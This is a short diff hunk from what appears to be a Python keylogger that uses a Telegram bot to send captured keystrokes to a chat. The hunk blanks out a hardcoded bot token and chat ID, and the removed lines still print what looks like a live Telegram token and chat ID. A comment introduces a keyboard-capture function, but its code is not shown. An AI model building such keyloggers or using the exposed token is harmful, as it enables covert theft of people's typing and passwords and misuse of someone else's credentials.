@@ -6,8 +6,8 @@ import telebot
 from datetime import datetime
 
 # Telegram Bot Configuration
-TOKEN = '8766958505:AAFTD1tfXg1_zC8IXBPYoy9DprHLGjLG8qQ'
-CHAT_ID = '6667155546'
+TOKEN = ''
+CHAT_ID = ''
 bot = telebot.TeleBot(TOKEN)
 
 # Function to capture keyboard events
